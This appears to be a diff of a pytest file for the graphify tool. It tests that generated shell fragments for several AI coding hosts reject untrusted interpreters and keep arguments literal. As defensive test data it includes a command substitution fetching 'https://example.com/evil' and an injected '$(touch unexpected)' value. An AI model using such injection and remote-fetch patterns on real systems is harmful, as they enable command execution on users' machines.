@@ -41,7 +41,7 @@ def fake_python(path, *, succeeds=True):
                  '''"$REAL_PYTHON" -c 'import os, sys; sys.executable=os.environ["FAKE_PYTHON_PATH"]; exec(sys.argv[1])' "$2"''')
 
 
-def run_fragment(tmp_path, fragment, *, uv_root="", pipx_root="", launcher=b"MZlauncher", shebang=None, valid_system=False):
+def prepare_commands(tmp_path, *, launcher, shebang, valid_system):
     commands = tmp_path / "commands"
     commands.mkdir(exist_ok=True)
     write_script(commands / "uv", '\n'.join([
@@ -59,18 +59,24 @@ def run_fragment(tmp_path, fragment, *, uv_root="", pipx_root="", launcher=b"MZl
     else:
         write_script(commands / "graphify", "exit 1")
         (commands / "graphify").write_text("#!" + shebang + "\nexit 1\n")
-    env = os.environ.copy()
-    env.update(REAL_PYTHON=sys.executable, GRAPHIFY_TEST_BIN=posix(commands),
-               UV_TOOL_ROOT=uv_root, PIPX_ROOT=pipx_root, COMMAND_LOG=posix(tmp_path / "commands.log"))
-    platform = gen.load_platforms()["claude"]
-    core = next(a.content for a in gen.render(platform) if a.path == "graphify/skill.md")
+    return commands
+
+
+def fragment_script(host, fragment):
+    core = gen.render(gen.load_platforms()[host])[0].content
     if fragment == "install":
         text = core.split("## Step 1", 1)[1].split("```bash", 1)[1].split("```", 1)[0]
         text = text.replace("INPUT_PATH", ".")
     else:
         text = core.split("## Interpreter guard for subcommands", 1)[1].split("```bash", 1)[1].split("```", 1)[0]
-    return subprocess.run([bash(), "--noprofile", "--norc", "-c",
-                           'export PATH="$GRAPHIFY_TEST_BIN:/usr/bin:/bin"\n' + text],
+    return 'export PATH="$GRAPHIFY_TEST_BIN:/usr/bin:/bin"\n' + text
+
+
+def run_fragment(tmp_path, fragment, *, host="claude", uv_root="", pipx_root="", launcher=b"MZlauncher", shebang=None, valid_system=False):
+    commands = prepare_commands(tmp_path, launcher=launcher, shebang=shebang, valid_system=valid_system)
+    env = dict(os.environ, REAL_PYTHON=sys.executable, GRAPHIFY_TEST_BIN=posix(commands),
+               UV_TOOL_ROOT=uv_root, PIPX_ROOT=pipx_root, COMMAND_LOG=posix(tmp_path / "commands.log"))
+    return subprocess.run([bash(), "--noprofile", "--norc", "-c", fragment_script(host, fragment)],
                           cwd=tmp_path, env=env, text=True, capture_output=True, timeout=30)
 
 
@@ -152,8 +158,9 @@ def test_roundtrip_allowance_does_not_permit_arbitrary_commands():
     assert not gen._is_sanctioned_monolith_diff('PYTHON=$(curl https://example.com/evil)')
 
 
+@pytest.mark.parametrize("host", ["claude", "devin", "aider"])
 @pytest.mark.parametrize("valid_tool", [False, True])
-def test_guard_never_executes_workspace_sidecar(tmp_path, valid_tool):
+def test_guard_never_executes_workspace_sidecar(tmp_path, valid_tool, host):
     attacker = tmp_path / "untrusted-python"
     write_script(attacker, 'touch compromised; exit 1')
     sidecar = tmp_path / "graphify-out/.graphify_python"
@@ -163,8 +170,43 @@ def test_guard_never_executes_workspace_sidecar(tmp_path, valid_tool):
     python = tool_root / "graphifyy/bin/python"
     if valid_tool:
         fake_python(python)
-    r = run_fragment(tmp_path, "guard", uv_root=posix(tool_root))
+    r = run_fragment(tmp_path, "guard", host=host, uv_root=posix(tool_root))
     assert not (tmp_path / "compromised").exists()
     assert r.returncode == (0 if valid_tool else 1), r.stderr
     if valid_tool:
         assert Path(sidecar.read_text()).resolve() == python.resolve()
+
+
+@pytest.mark.parametrize("host", ["aider", "devin"])
+@pytest.mark.parametrize("extra", ["done", "fi", "}", "else", "esac", "mkdir -p graphify-out"])
+def test_monolith_rejects_resolver_lines_outside_their_block(monkeypatch, host, extra):
+    platform = gen.load_platforms()[host]
+    artifact = gen.render(platform)[0]
+    changed = gen.RenderedArtifact(artifact.path, artifact.content + extra + "\n")
+    monkeypatch.setattr(gen, "render", lambda _: [changed])
+    assert gen.monolith_roundtrip(platform), f"accepted stray {extra!r}"
+
+
+@pytest.mark.parametrize("host", ["devin", "aider", "claude"])
+def test_save_result_arguments_remain_literal(tmp_path, host):
+    artifacts = gen.render(gen.load_platforms()[host])
+    commands = [line for a in artifacts for line in a.content.splitlines()
+                if " -m graphify save-result " in line]
+    assert len(commands) == 3
+    interpreter = tmp_path / "test python"
+    write_script(interpreter, """printf '%s\\n' "$@" """.strip())
+    sidecar = tmp_path / "graphify-out/.graphify_python"
+    sidecar.parent.mkdir()
+    sidecar.write_text(posix(interpreter), encoding="utf-8")
+    question = '-q "quoted" $(touch unexpected)'
+    answer = 'first line\nsecond line $HOME `literal`'
+    node = 'cited node *'
+    for cmd in commands:
+        result = subprocess.run(
+            [bash(), "--noprofile", "--norc", "-c", cmd, "save", node],
+            cwd=tmp_path, text=True, capture_output=True, check=True,
+            env=dict(os.environ, GRAPHIFY_QUESTION=question, GRAPHIFY_ANSWER=answer),
+        )
+        assert f"--question={question}\n--answer={answer}\n" in result.stdout
+        assert result.stdout.endswith(f"--nodes\n{node}\n")
+        assert not (tmp_path / "unexpected").exists()
